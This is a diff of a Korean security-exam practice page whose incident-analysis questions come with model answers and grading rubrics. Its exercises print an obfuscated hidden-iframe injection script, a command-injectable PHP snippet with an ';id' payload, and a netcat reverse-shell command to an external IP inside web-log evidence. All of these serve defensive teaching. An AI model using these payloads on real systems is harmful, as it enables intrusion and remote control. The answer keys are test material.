 <div class="q-head"><span class="q-no">11</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">확장자 위장</span><span class="tag">난이도 중</span></div>
-<p class="q-body">10번 로그의 update.jpg를 확보해 파일의 처음 두 바이트를 확인하려 한다. 이 파일이 윈도우 실행 파일이라면 처음 두 바이트는 무엇인지 16진수와 ASCII 문자로 쓰시오.</p>
+<p class="q-body">10번 로그의 scan_1210.pdf를 확보해 파일의 처음 두 바이트를 확인하려 한다. 이 파일이 윈도우 실행 파일이라면 처음 두 바이트는 무엇인지 16진수와 ASCII 문자로 쓰시오.</p>
 <div class="write-lines"></div>
 <details class="ans"><summary>모범답안과 해설</summary>
 <p><span class="ans-key">모범답안</span> 4D 5A ("MZ")</p>
 <p>인정 답안: "0x4D5A", "MZ".</p>
-<p>채점 기준(3점): 16진수와 문자 각 1.5점. JPEG의 시그니처(Signature)인 FF D8 FF를 쓰면 0점.</p>
-<p>해설: 윈도우 실행 파일(PE, Portable Executable)은 파일 맨 앞 헤더의 "MZ"로 시작한다. JPEG은 FF D8 FF로 시작한다. 확장자는 이름일 뿐이므로 Content-Type과 파일 첫 바이트(매직 넘버, Magic Number)로 형식을 판단한다. <code>file</code> 명령이 같은 원리로 형식을 알려 준다.</p>
+<p>채점 기준(3점): 16진수와 문자 각 1.5점. PDF의 시그니처(Signature)인 25 50 44 46("%PDF")을 쓰면 0점.</p>
+<p>해설: 윈도우 실행 파일(PE, Portable Executable)은 파일 맨 앞 헤더의 "MZ"로 시작한다. 진짜 PDF라면 "%PDF"로 시작한다. 확장자는 이름일 뿐이므로 Content-Type과 파일 첫 바이트, 곧 매직 넘버(Magic Number)로 형식을 판단한다. <code>file</code> 명령이 같은 원리로 형식을 알려 준다.</p>
 </details>
 </section>
 
 <section class="q" id="q12">
-<div class="q-head"><span class="q-no">12</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">드라이브 바이 다운로드</span><span class="tag">난이도 하</span><span class="tag hot">빈출</span></div>
-<p class="q-body">방문만으로 악성코드가 설치되는 공격에서 ㉠ 숨겨진 코드가 심겨 방문자를 넘겨주는 정상 사이트와 ㉡ 공격 코드·악성코드를 실제로 내려 주는 서버를 각각 무엇이라 하는지 쓰시오.</p>
-<div class="write-lines"></div>
+<div class="q-head"><span class="q-no">12</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">경유지 분석</span><span class="tag">난이도 중</span></div>
+<p class="q-body">협회 사이트 운영자가 변조 여부를 조사해 다음 두 기록을 찾았다. ㉠ [가]의 코드가 방문자 브라우저에서 하는 일과 방문자 화면에 아무것도 보이지 않는 이유를 쓰고, ㉡ [나]의 파일이 서버로 올라온 것인지 서버에서 내려간 것인지를 판단 근거가 된 값과 함께 쓰고, 전송한 계정을 쓰시오.</p>
+<div class="q-box"><pre><code>[가] 첫 페이지 소스의 한 줄
+&lt;script&gt;document.write(unescape("%3Ciframe%20src%3D%22http%3A%2F%2Fad-stat.example.net%2Fv.php%3Fk%3D3%22%20width%3D%220%22%20height%3D%220%22%3E%3C%2Fiframe%3E"));&lt;/script&gt;
+
+[나] /var/log/xferlog
+Wed Dec  9 02:41:18 2026 1 203.0.113.212 21904 /var/www/html/js/menu.js b _ i r siteop ftp 0 * c</code></pre></div>
+<div class="write-lines"></div><div class="write-lines"></div>
 <details class="ans"><summary>모범답안과 해설</summary>
-<p><span class="ans-key">모범답안</span> ㉠ 경유지 ㉡ 유포지</p>
-<p>인정 답안: ㉠ "중계지", "랜딩 전 경유 사이트" ㉡ "배포지", "악성코드 배포 서버".</p>
-<p>채점 기준(3점): 각 1.5점. 둘을 바꿔 쓰면 0점.</p>
-<p>해설: 드라이브 바이 다운로드(Drive-by Download)에서 경유지는 방문자가 많은 정상 사이트이고 그 자신도 피해자다. 유포지는 익스플로잇 킷(Exploit Kit)과 악성코드를 둔 곳으로, 경유지 하나가 치료되어도 다른 경유지에 다시 연결되어 계속 쓰인다. 그래서 차단 목록(Denylist)에는 유포지와 C&amp;C(Command and Control)를 올리고, 경유지 운영자에게는 변조 사실을 통보한다.</p>
+<p><span class="ans-key">모범답안</span> ㉠ 인코딩된 문자열을 풀어 <code>&lt;iframe src="http://ad-stat.example.net/v.php?k=3" width="0" height="0"&gt;</code>를 페이지에 써 넣는다. 그래서 방문자 브라우저가 그 외부 주소를 자동으로 요청한다. 프레임(Frame)의 가로·세로가 0이라 화면에 보이지 않는다. ㉡ 서버로 올라온 것(업로드)이다. 방향 열의 값이 i(incoming)다. 계정은 siteop.</p>
+<p>인정 답안: ㉠ "보이지 않는 프레임으로 외부 사이트(중간 리다이렉트·유포지)를 불러온다". ㉡ "들어옴", "업로드".</p>
+<p>채점 기준(3점): ㉠ 1.5점(하는 일 0.75 + 보이지 않는 이유 0.75). ㉡ 1.5점(방향과 근거 i 1 + 계정 0.5). ㉡을 다운로드로 쓰면 ㉡의 방향 점수 0점.</p>
+<p>해설: <code>unescape</code>로 풀어서 <code>document.write</code>로 써 넣으면 소스에서 "iframe"이라는 글자를 검색해도 걸리지 않는다. 풀린 iframe은 크기가 0이라 사용자는 알아채지 못하지만 브라우저는 그 주소를 요청하므로, 방문자의 프록시(Proxy) 로그에는 이 사이트 직후 ad-stat.example.net 요청이 남는다. 이 사이트가 경유지다. xferlog의 열은 시각, 전송 시간(초), 원격 호스트, 바이트 수, 파일 이름, 전송 형식(b 이진), 특수 처리(_ 없음), 방향(i 들어옴·o 나감), 접근 방식(r 실계정), 사용자 이름, 서비스, 인증 방식, 인증된 사용자 ID, 완료 상태(c 완료) 순이다. 새벽에 처음 보는 IP(203.0.113.212)가 실계정으로 웹 루트의 스크립트를 올렸다면, 그 계정의 로그인 기록과 파일 내용(저장소·배포본과 비교)을 이어서 확인한다.</p>
 </details>
 </section>
 
 <section class="q" id="q13">
-<div class="q-head"><span class="q-no">13</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">워터링 홀</span><span class="tag">난이도 하</span><span class="tag hot">빈출</span></div>
+<div class="q-head"><span class="q-no">13</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">공격 기법 식별</span><span class="tag">난이도 하</span><span class="tag hot">빈출</span></div>
 <p class="q-body">공격자가 특정 산업 종사자들이 자주 방문하는 협회 사이트를 변조해 두고, 그 산업에 속한 기업의 IP 대역에서 온 방문자에게만 악성 스크립트를 전달했다. 이 공격 기법의 이름을 쓰시오.</p>
 <div class="write-lines"></div>
 <details class="ans"><summary>모범답안과 해설</summary>
 <p><span class="ans-key">모범답안</span> 워터링 홀(Watering Hole) 공격</p>
 <p>인정 답안: "물웅덩이 공격", 영문 표기.</p>
-<p>채점 기준(3점): 워터링 홀만 정답(3점). "드라이브 바이 다운로드"는 감염 방식이므로 이 문제(표적 집단이 찾는 사이트를 노림)의 답으로는 0점. "스피어 피싱(Spear Phishing)"은 0점.</p>
+<p>채점 기준(3점): 워터링 홀만 정답(3점). "드라이브 바이 다운로드(Drive-by Download)"는 감염 방식이므로 이 문제(표적 집단이 찾는 사이트를 노림)의 답으로는 0점. "스피어 피싱(Spear Phishing)"은 0점.</p>
 <p>해설: 워터링 홀은 표적에게 직접 찾아가는 대신 표적이 반드시 들르는 곳에서 기다리는 표적형 공격이다. 출발지 IP나 브라우저 언어로 방문자를 골라 공격 코드를 주면 일반 방문자와 외부 점검자는 아무것도 받지 못해 오래 들키지 않는다. 지능형 지속 위협(APT, Advanced Persistent Threat)의 초기 침투 수단으로 쓰인다.</p>
 </details>
 </section>
 
 <section class="q" id="q14">
 <div class="q-head"><span class="q-no">14</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">Sysmon</span><span class="tag">난이도 중</span></div>
-<p class="q-body">Sysmon 이벤트에서 ㉠ 프로세스 생성, ㉡ 네트워크 연결, ㉢ DNS 질의를 기록하는 이벤트 ID를 각각 쓰시오.</p>
+<p class="q-body">Sysmon 이벤트에서 ㉠ 파일 생성, ㉡ 레지스트리 값 설정, ㉢ DNS 질의를 기록하는 이벤트 ID를 각각 쓰시오.</p>
 <div class="write-lines"></div>
 <details class="ans"><summary>모범답안과 해설</summary>
-<p><span class="ans-key">모범답안</span> ㉠ 1 ㉡ 3 ㉢ 22</p>
+<p><span class="ans-key">모범답안</span> ㉠ 11 ㉡ 13 ㉢ 22</p>
 <p>인정 답안: 없음.</p>
-<p>채점 기준(3점): 하나당 1점.</p>
-<p>해설: Sysmon(System Monitor)은 Microsoft-Windows-Sysmon/Operational 로그에 이벤트 1(프로세스 생성: 이미지, 명령줄, 부모, 해시), 3(네트워크 연결), 11(파일 생성), 13(레지스트리[Registry] 값 설정), 22(DNS 질의) 등을 남긴다. 윈도우 보안 로그의 4688(프로세스 생성)과 혼동하지 않는다. 4688은 감사 정책(Audit Policy)을 켜야 하고 명령줄은 별도 정책을 켜야 남는다. Sysmon의 UtcTime은 UTC다.</p>
+<p>채점 기준(3점): 하나당 1점. ㉠에 1(프로세스 생성), ㉡에 12(레지스트리[Registry] 키 생성·삭제)를 쓰면 0점.</p>
+<p>해설: Sysmon(System Monitor)은 Microsoft-Windows-Sysmon/Operational 로그에 이벤트 1(프로세스 생성: 이미지, 명령줄, 부모, 해시), 3(네트워크 연결), 11(파일 생성), 13(레지스트리 값 설정), 22(DNS 질의) 등을 남긴다. 개념편 5절의 PC 기록에서는 실행 파일을 떨어뜨린 흔적이 11, Run 키 등록(지속성[Persistence])이 13으로 남았다. 윈도우 보안 로그의 4688(프로세스 생성)과 혼동하지 않는다. 4688은 감사 정책(Audit Policy)을 켜야 하고 명령줄은 별도 정책을 켜야 남는다. Sysmon의 UtcTime은 UTC다.</p>
 </details>
 </section>
 
@@ -213,7 +226,7 @@ cat: ( ㉠ ): No such file or directory
 <div class="write-lines"></div>
 <details class="ans"><summary>모범답안과 해설</summary>
 <p><span class="ans-key">모범답안</span> UTF-16LE(유니코드) 문자열을 Base64로 인코딩한 것</p>
-<p>인정 답안: "유니코드 리틀 엔디언 + Base64".</p>
+<p>인정 답안: "유니코드 리틀 엔디언(Little Endian) + Base64".</p>
 <p>채점 기준(3점): Base64 1.5점, UTF-16LE 1.5점. "암호화(Encryption)"라고 쓰면 0점. 복호화(Decryption) 키 없이 누구나 풀 수 있는 인코딩이다.</p>
 <p>해설: <code>-enc</code>는 -EncodedCommand의 줄임형이다. 영문자를 UTF-16LE(LE는 리틀 엔디언[Little Endian], 낮은 자리 바이트를 앞에 둔다)로 쓰면 글자마다 0x00 바이트가 붙어 Base64 결과에 "A"가 한 글자 걸러 끼는 모양(SQBFAFgA…)이 된다. 앞부분을 풀면 <code>IEX (New-</code>, 곧 무언가를 내려받아 메모리에서 실행하는 형태다. PowerShell 스크립트 블록 로깅(Script Block Logging, 이벤트 4104)을 켜 두면 디코딩된 내용이 그대로 남는다.</p>
 </details>
@@ -241,15 +254,17 @@ cat: ( ㉠ ): No such file or directory
 </section>
 
 <section class="q" id="q17">
-<div class="q-head"><span class="q-no">17</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">strace</span><span class="tag">난이도 중</span></div>
-<p class="q-body">분석 환경에서 표본을 strace로 추적한 결과의 한 줄이다. 반환값 <code>-1 EINPROGRESS</code>가 뜻하는 것을 쓰고, 이것이 연결 실패인지 아닌지 밝히시오.</p>
-<div class="q-box"><pre><code>3102  connect(3, {sa_family=AF_INET, sin_port=htons(443), sin_addr=inet_addr("198.51.100.50")}, 16) = -1 EINPROGRESS (Operation now in progress)</code></pre></div>
-<div class="write-lines"></div>
+<div class="q-head"><span class="q-no">17</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">원인 코드 수정</span><span class="tag">난이도 중</span></div>
+<p class="q-body">다음 PHP 페이지는 <code>trace.php?ip=192.0.2.1%3Bid</code> 같은 요청을 받으면 id 명령까지 실행한다. 고친 코드에서 ㉠ 입력이 IP 주소 형식이 아니면 처리를 멈추는 조건문과 ㉡ <code>shell_exec</code>에 넘기는 문자열 부분을 각각 쓰시오.</p>
+<div class="q-box"><pre><code>&lt;?php
+$ip = $_GET['ip'] ?? '';
+echo '&lt;pre&gt;' . htmlspecialchars(shell_exec('traceroute -n ' . $ip)) . '&lt;/pre&gt;';</code></pre></div>
+<div class="write-lines"></div><div class="write-lines"></div>
 <details class="ans"><summary>모범답안과 해설</summary>
-<p><span class="ans-key">모범답안</span> 비차단(non-blocking) 소켓의 연결이 아직 진행 중이라는 뜻이다. 실패가 아니다(완료 여부는 나중에 확인한다).</p>
-<p>인정 답안: "연결 시도 중", "연결 진행 중(정상)".</p>
-<p>채점 기준(3점): 의미 1.5점 + "실패 아님" 1.5점.</p>
-<p>해설: 비차단 소켓에서 connect는 연결이 끝날 때까지 기다리지 않고 바로 −1과 EINPROGRESS를 돌려준다. 프로그램은 이후 poll·select로 완료를 확인한다. 따라서 이 줄은 "198.51.100.50:443으로 연결을 시도했다"는 행위의 증거이고, 이 주소는 침해 지표(IoC, Indicator of Compromise)로 쓴다. strace의 <code>-f</code> 옵션 때문에 줄 앞에 PID(3102)가 붙었다.</p>
+<p><span class="ans-key">모범답안</span> ㉠ <code>if (!filter_var($ip, FILTER_VALIDATE_IP)) { http_response_code(400); exit('invalid ip'); }</code> ㉡ <code>'traceroute -n ' . escapeshellarg($ip)</code></p>
+<p>인정 답안: ㉠ 처음(^)과 끝($)을 고정한 IPv4 주소 정규식으로 <code>preg_match</code> 검사를 하고 실패하면 멈추는 코드. 응답 코드 없이 <code>exit</code>만 해도 인정.</p>
+<p>채점 기준(3점): ㉠ 1.5점(형식 검증 1 + 실패 시 중단 0.5). ㉡ 1.5점(<code>escapeshellarg</code>로 감싸 이어 붙임). 세미콜론만 지우는 식의 금지 문자 제거(<code>str_replace(';', '', $ip)</code>)는 ㉠ 0점이다. 파이프, &amp;&amp;, 백틱, <code>$(</code> 같은 다른 메타문자가 그대로 남는다.</p>
+<p>해설: 고치는 원리는 두 겹이다. 먼저 허용 목록 검증(Input Validation)으로 IP 주소 형식이 아닌 값은 셸까지 가지 못하게 한다. <code>FILTER_VALIDATE_IP</code>는 IPv4·IPv6(Internet Protocol version 6) 주소가 아니면 false를 돌려주므로 <code>192.0.2.1;id</code>는 여기서 거부된다. 다음으로 <code>escapeshellarg</code>가 값 전체를 작은따옴표로 감싸 셸이 하나의 인자로만 해석하게 한다. 검증이 나중에 느슨해져도 명령 구분자가 명령으로 해석되지 않게 하는 이중 방어다. 셸을 거치지 않는 방법이 있으면 그것이 더 낫다. 출력의 <code>htmlspecialchars</code>는 원래 코드에도 있던 화면 출력 쪽 방어(XSS)라 그대로 둔다.</p>
 </details>
 </section>
 
@@ -270,7 +285,7 @@ cat: ( ㉠ ): No such file or directory
 <h2 id="p2">서술형</h2>
 
 <section class="q" id="q19">
-<div class="q-head"><span class="q-no">19</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">(12점)</span><span class="tag">리버스 셸</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
+<div class="q-head"><span class="q-no">19</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">(12점)</span><span class="tag">원격 셸과 방화벽</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
 <p class="q-body">인바운드 연결을 22·80·443번만 허용하는 방화벽 뒤의 웹 서버에서 공격자가 원격 셸을 얻었다. ① 이 원격 셸이 방화벽을 통과할 수 있었던 원리를 연결 방향 중심으로 설명하고, ② 서버에서 이 셸을 찾아낼 수 있는 근거 두 가지와 ③ 재발 방지 대책 세 가지를 쓰시오.</p>
 <div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
 <details class="ans"><summary>모범답안과 해설</summary>
@@ -297,7 +312,7 @@ cat: ( ㉠ ): No such file or directory
 <li>③ 적재형 커널 모듈, 곧 LKM(Loadable Kernel Module) 루트킷이 시스템 호출이나 /proc의 내용 자체를 바꾸면 정적 도구도 같은 거짓 결과를 받는다. 이때는 시스템 밖의 관점을 쓴다: 경계 방화벽·네트워크 탭으로 본 연결, 다른 매체로 부팅한 뒤의 디스크 검사(패키지 해시 비교), 메모리 덤프 분석, 커널 오염(Kernel Taint) 값과 커널 메시지 확인.</li>
 </ul>
 <p>채점 기준(12점): ① 3.6점(다른 경로 비교 2.4 + 어긋남 = 은닉 1.2), ② 3.6점(교체·선적재 회피 2.4 + 외부 매체 1.2), ③ 4.8점(커널 층 한계 2.4 + 대안 2개 각 1.2).</p>
-<p>해설: 교차 관점 비교(Cross-View Comparison)의 강점은 시그니처를 몰라도 은닉 자체를 드러낸다는 것이다. 다만 "정적 도구에 보이면 사용자 모드, 정적 도구에도 안 보이고 외부에서만 보이면 커널 모드"라는 판단은 근거의 강도를 말할 뿐 커널 층이 깨끗하다는 증명은 아니다. 관리자 권한이 탈취된 시스템은 결국 재설치한다(21번).</p>
+<p>해설: 교차 관점 비교(Cross-View Comparison)의 강점은 시그니처를 몰라도 은닉 자체를 드러낸다는 것이다. 다만 "정적 도구에 보이면 사용자 모드, 정적 도구에도 안 보이고 외부에서만 보이면 커널 모드(Kernel Mode)"라는 판단은 근거의 강도를 말할 뿐 커널 층이 깨끗하다는 증명은 아니다. 관리자 권한이 탈취된 시스템은 결국 재설치한다(21번).</p>
 </details>
 </section>
 
@@ -309,7 +324,7 @@ cat: ( ㉠ ): No such file or directory
 <p><span class="ans-key">모범답안</span></p>
 <ul>
 <li>이유: 루트킷이 있다는 것은 공격자가 관리자(root) 권한을 가졌다는 뜻이다. 관리자 권한이면 명령어·라이브러리·커널·로그·점검 도구의 결과까지 조작할 수 있으므로, 찾아낸 것을 지워도 다른 백도어(Backdoor)가 남지 않았다는 것을 그 시스템 안에서 확인할 방법이 없다.</li>
-<li>지킬 사항: ① 재설치 전에 메모리와 디스크 이미지를 확보하고 해시를 기록한다(증거 보존). ② 외부 로그로 침입 경로를 찾아 그 취약점을 패치한 뒤에 서비스에 연결한다. ③ 백업은 침입 시점 이전의 것만 쓴다(침입 후 백업에는 백도어가 들어 있다). ④ 서버에 있던 모든 비밀값(계정 암호, SSH 키, 인증서 개인키[Private Key], DB 접속 정보, API 키)을 교체한다. ⑤ 같은 침해 지표로 다른 서버를 검색하고, 복구 뒤 강화 감시를 한다.</li>
+<li>지킬 사항: ① 재설치 전에 메모리와 디스크 이미지를 확보하고 해시를 기록한다(증거 보존). ② 외부 로그로 침입 경로를 찾아 그 취약점을 패치한 뒤에 서비스에 연결한다. ③ 백업은 침입 시점 이전의 것만 쓴다(침입 후 백업에는 백도어가 들어 있다). ④ 서버에 있던 모든 비밀값(계정 암호, SSH 키, 인증서 개인키[Private Key], DB 접속 정보, API 키)을 교체한다. ⑤ 같은 침해 지표(IoC, Indicator of Compromise)로 다른 서버를 검색하고, 복구 뒤 강화 감시를 한다.</li>
 </ul>
 <p>채점 기준(12점): 이유 4.8점(root 권한 → 모든 결과 조작 가능 2.4 + 깨끗함 증명 불가 2.4), 지킬 사항 3개 각 2.4점.</p>
 <p>해설: 침해사고(Security Incident) 대응의 근절(Eradication)은 "보이는 것 삭제"가 아니라 "원인과 거점 제거"다. 침입에서 탐지까지의 체류 시간(Dwell Time)이 길수록 더 오래된 백업이 필요하다. 루트킷은 침입 경로를 알려 주지 않으므로 원인 분석은 외부 로그와 확보한 이미지로 한다.</p>
@@ -333,7 +348,7 @@ cat: ( ㉠ ): No such file or directory
 </section>
 
 <section class="q" id="q23">
-<div class="q-head"><span class="q-no">23</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">(12점)</span><span class="tag">워터링 홀</span><span class="tag">난이도 상</span></div>
+<div class="q-head"><span class="q-no">23</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">(12점)</span><span class="tag">외부 재현 실패</span><span class="tag">난이도 상</span></div>
 <p class="q-body">회사 직원 여러 명이 같은 협회 사이트를 방문한 뒤 감염되었으나, 외부 점검 업체는 그 사이트에서 악성코드를 찾지 못했다. ① 점검 업체가 찾지 못한 가능한 이유를 쓰고, ② 회사가 이를 확인할 수 있는 방법 두 가지를 쓰시오.</p>
 <div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
 <details class="ans"><summary>모범답안과 해설</summary>
@@ -382,7 +397,7 @@ cat: ( ㉠ ): No such file or directory
 <h2 id="p3">실무형</h2>
 
 <section class="q" id="q26">
-<div class="q-head"><span class="q-no">26</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">(16점)</span><span class="tag">리버스 셸 사고 분석</span><span class="tag">난이도 상</span><span class="tag hot">빈출</span></div>
+<div class="q-head"><span class="q-no">26</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">(16점)</span><span class="tag">웹 서버 사고 분석</span><span class="tag">난이도 상</span><span class="tag hot">빈출</span></div>
 <p class="q-body">웹 서버 web03(10.0.0.17, Apache, 서버 시간대 KST)에서 수집한 기록이다. 물음에 답하시오.</p>
 <div class="q-box"><pre><code>[A] /var/log/apache2/access.log (셸 프로세스를 종료한 뒤 확보한 사본)
 198.51.100.140 - - [09/Dec/2026:01:15:20 +0900] "GET /cgi-bin/nslookup.cgi?domain=example.com HTTP/1.1" 200 731 "-" "python-requests/2.31.0"
@@ -398,7 +413,7 @@ Dec  9 01:22:05 web03 kernel: [40211.118342] WEB-OUT IN= OUT=eth0 SRC=10.0.0.17 
 
 [D] SIEM 경보
 2026-12-08T16:58:10Z host=web03 rule="Shell with outbound network connection" process=sh dst=198.51.100.140:9001</code></pre></div>
-<p class="q-body">(1) 이 사고에서 일어난 공격 두 가지를 순서대로 쓰고 각각의 근거가 된 기록(기호와 내용)을 쓰시오. (2) [B]의 a2 값을 해석하고, 왜 이런 형태로 기록되었는지 쓰시오. (3) [A]~[D]를 KST 타임라인으로 정리하고, 첫 명령 실행에서 탐지까지 걸린 시간을 쓰시오. (4) 격리·근절·재발 방지 대책을 각각 하나 이상 쓰시오.</p>
+<p class="q-body">(1) 이 사고에서 일어난 공격 두 가지를 순서대로 쓰고 각각의 근거가 된 기록(기호와 내용)을 쓰시오. (2) [B]의 a2 값을 해석하고, 왜 이런 형태로 기록되었는지 쓰시오. (3) [A]~[D]를 KST 타임라인으로 정리하고, 첫 명령 실행에서 탐지까지 걸린 시간을 쓰시오. (4) 이 사고 보고서의 "원인"과 "영향" 항목에 쓸 내용을 쓰고, 격리·근절·재발 방지 대책을 각각 하나 이상 쓰시오.</p>
 <div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
 <details class="ans"><summary>모범답안과 해설</summary>
 <p><span class="ans-key">모범답안</span></p>
@@ -406,16 +421,16 @@ Dec  9 01:22:05 web03 kernel: [40211.118342] WEB-OUT IN= OUT=eth0 SRC=10.0.0.17 
 <li>(1) ① 운영체제 명령 삽입: [A] 2행의 domain 값에 <code>%7C</code>(파이프)와 id가 붙었고 응답 54바이트(id 출력 길이), [B]에서 같은 초에 웹 서버 계정(uid=33, auid unset)이 <code>sh -c</code>로 그 명령을 실행. ② 리버스 셸: [A] 3행의 domain 값이 <code>example.com|nc 198.51.100.140 9001 -e /bin/sh</code>(셸을 외부 9001번 연결에 붙이는 명령), [C]에서 같은 초에 UID 33이 198.51.100.140:9001로 SYN, [D]에서 셸 프로세스의 외부 연결 경보.</li>
 <li>(2) a2는 <code>nslookup example.com|id</code>의 16진수다. 인자에 공백이 있으면 auditd는 로그 구분을 깨지 않도록 문자열 대신 16진수로 기록한다. <code>ausearch -i</code>로 풀어 볼 수 있다.</li>
 <li>(3) 01:15:20 정상 형태 요청(정찰·기능 확인) → 01:17:42 명령 삽입 성공([A] 2행, [B] 1796746662 = 12-09 01:17:42) → 01:22:05 리버스 셸 명령과 아웃바운드 연결([A] 3행, [C]) → 01:58:10 탐지([D] 16:58:10Z + 9시간 = 12-09 01:58:10). 첫 명령 실행에서 탐지까지 40분 28초(셸 성립부터는 36분 5초).</li>
-<li>(4) 격리: 198.51.100.140을 경계 방화벽에서 차단, web03을 격리 VLAN(Virtual LAN, 논리적으로 나눈 LAN[Local Area Network])으로 옮기고 nslookup.cgi 접근 차단(증거 보존 뒤 셸 프로세스 종료). 근절: nslookup.cgi의 입력 검증(도메인 형식 허용 목록)과 셸 호출 제거, 셸 세션에서 설치된 파일·cron 등 지속성(Persistence) 장치 확인·제거. 재발 방지: 웹 서버 계정의 아웃바운드 허용 목록(Egress 필터링), 웹 방화벽(WAF, Web Application Firewall) 규칙, execve 감사 유지·경보.</li>
+<li>(4) 원인: nslookup.cgi가 domain 입력을 검증하지 않고 셸 명령에 이어 붙임(명령 삽입 취약점), 웹 서버 계정의 아웃바운드 연결이 제한되지 않음. 영향: 공격자가 01:22:05부터 셸을 종료할 때까지 www-data(UID 33) 권한의 셸을 썼다(확인). 그 권한으로 읽을 수 있던 설정 파일의 DB 접속 정보 등이 노출되었을 수 있으나 유출은 확인되지 않았다(추정). 격리: 198.51.100.140을 경계 방화벽에서 차단, web03을 격리 VLAN(Virtual LAN, 논리적으로 나눈 LAN[Local Area Network])으로 옮기고 nslookup.cgi 접근 차단(증거 보존 뒤 셸 프로세스 종료). 근절: nslookup.cgi의 입력 검증(도메인 형식 허용 목록)과 셸 호출 제거, 셸 세션에서 설치된 파일·cron 등 지속성(Persistence) 장치 확인·제거. 재발 방지: 웹 서버 계정의 아웃바운드 허용 목록(Egress 필터링), 웹 방화벽(WAF, Web Application Firewall) 규칙, execve 감사 유지·경보.</li>
 </ul>
-<p>채점 기준(16점): (1) 공격 2개 각 1.6점 + 근거 각 1.6점 = 6.4점(근거에 기호와 값이 없으면 각 0.8점). (2) 해석 1.6점 + 16진수 이유 1.6점. (3) 타임라인 순서 2.4점(UTC 변환 오류 시 0.8점) + 소요 시간 1.6점(40분 28초 또는 36분 5초 중 기준을 밝힌 값). (4) 세 항목 각 0.8점.</p>
-<p>해설: 같은 초에 찍힌 웹 로그·감사 로그·커널 로그가 서로의 근거가 된다. 인과를 주장할 때는 시각만이 아니라 UID 33(www-data), 목적지 198.51.100.140:9001 같은 공통값을 둘 이상 짚는다. [D]는 UTC이므로 날짜가 12-08로 보이지만 KST로는 12-09다. 이 변환을 놓치면 탐지가 침입보다 9시간 앞선 모순된 타임라인이 된다. nc의 <code>-e</code>는 연결에 프로그램을 붙이는 옵션으로, 그래서 [D]의 프로세스 이름이 sh다. [A] 3행의 크기 칸 <code>-</code>는 Combined 형식의 <code>%b</code>가 본문 0바이트를 찍는 방식이다. 접근 로그의 줄은 응답이 끝난 뒤 쓰이므로, 셸을 띄운 이 요청은 셸 세션이 끝난 뒤에야 파일에 나타난다. 셸이 살아 있는 동안 뜬 사본에는 이 줄이 없을 수 있으므로 감사 로그·커널 로그로 먼저 확인한다.</p>
+<p>채점 기준(16점): (1) 공격 2개 각 0.8점 + 근거 각 1.6점 = 4.8점(근거에 기호와 값이 없으면 각 0.8점). (2) 해석 1.6점 + 16진수 이유 1.6점. (3) 타임라인 순서 2.4점(UTC 변환 오류 시 0.8점) + 소요 시간 1.6점(40분 28초 또는 36분 5초 중 기준을 밝힌 값). (4) 원인 0.8점 + 영향 0.8점(확인된 사실과 추정을 구분하지 않으면 0.4점) + 격리·근절·재발 방지 각 0.8점 = 4점.</p>
+<p>해설: 같은 초에 찍힌 웹 로그·감사 로그·커널 로그가 서로의 근거가 된다. 인과를 주장할 때는 시각만이 아니라 UID 33(www-data), 목적지 198.51.100.140:9001 같은 공통값을 둘 이상 짚는다. [D]는 UTC이므로 날짜가 12-08로 보이지만 KST로는 12-09다. 이 변환을 놓치면 탐지가 침입보다 9시간 앞선 모순된 타임라인이 된다. nc의 <code>-e</code>는 연결에 프로그램을 붙이는 옵션으로, 그래서 [D]의 프로세스 이름이 sh다. [A] 3행의 크기 칸 <code>-</code>는 Combined 형식의 <code>%b</code>가 본문 0바이트를 찍는 방식이다. 접근 로그의 줄은 응답이 끝난 뒤 쓰이므로, 셸을 띄운 이 요청은 셸 세션이 끝난 뒤에야 파일에 나타난다. 셸이 살아 있는 동안 뜬 사본에는 이 줄이 없을 수 있으므로 감사 로그·커널 로그로 먼저 확인한다. 보고서 항목과 "확인된 사실과 추정의 구분"은 <a href="../concepts/k18-incident-scenarios.html#s8">개념편 8절</a>의 보고서 표를 따른다.</p>
 </details>
 </section>
 
 <section class="q" id="q27">
 <div class="q-head"><span class="q-no">27</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">(16점)</span><span class="tag">루트킷 판단</span><span class="tag">난이도 상</span></div>
-<p class="q-body">경계 방화벽에서 db03(10.0.0.31)이 203.0.113.200의 8443번으로 10분마다 새 연결을 여는 것이 확인되었다. 각 연결은 다음 연결이 열릴 때까지 유지되며, 담당자가 아래 명령을 실행하는 동안에도 방화벽 세션 표에는 db03의 그 연결 하나가 ESTABLISHED 상태로 남아 있었다. 담당자는 db03에서 읽기 전용 매체의 정적 도구로 다음을 확인했다. 그림 K18-P2는 결과를 정리한 것이다. 물음에 답하시오.</p>
+<p class="q-body">경계 방화벽에서 db03(10.0.0.31)이 203.0.113.200의 8443번으로 10분마다 새 연결을 여는 것이 확인되었다. 각 연결은 다음 연결이 열릴 때까지 유지되며, 담당자가 아래 명령을 실행하는 동안에도 방화벽 세션 표에는 db03의 그 연결 하나가 ESTABLISHED 상태로 남아 있었다. 담당자는 db03에서 읽기 전용 매체의 정적 도구로 다음을 확인했다. 그림 K18-P2는 결과를 정리할 표다. 물음에 답하시오.</p>
 <div class="q-box"><pre><code># ss -tanp | grep -c 203.0.113.200
 0
